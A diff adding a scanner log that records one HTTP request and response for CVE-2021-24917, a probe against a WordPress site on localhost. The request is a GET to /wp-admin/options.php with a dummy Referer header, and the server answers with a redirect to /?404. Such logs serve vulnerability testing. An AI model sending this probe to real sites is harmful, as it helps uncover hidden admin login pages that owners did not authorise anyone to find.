@@ -1,0 +1,21 @@
+[CVE-2021-24917] Dumped HTTP request for http://127.0.0.1:8831/wp-admin/options.php
+
+
+GET /wp-admin/options.php HTTP/1.1
+Host: 127.0.0.1:8831
+User-Agent: Mozilla/5.0 (Debian; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/129.0.0.0 Safari/537.36
+Referer: something
+Accept-Encoding: gzip
+
+
+[CVE-2021-24917] Dumped HTTP response http://127.0.0.1:8831/wp-admin/options.php
+
+HTTP/1.1 302 Found
+Content-Type: text/html; charset=UTF-8
+Date: Fri, 06 Nov 2026 12:15:18 GMT
+Location: http://127.0.0.1:8831/?404
+Server: Apache/2.4.54 (Debian)
+X-Powered-By: PHP/7.4.33
+Content-Length: 0
+
+
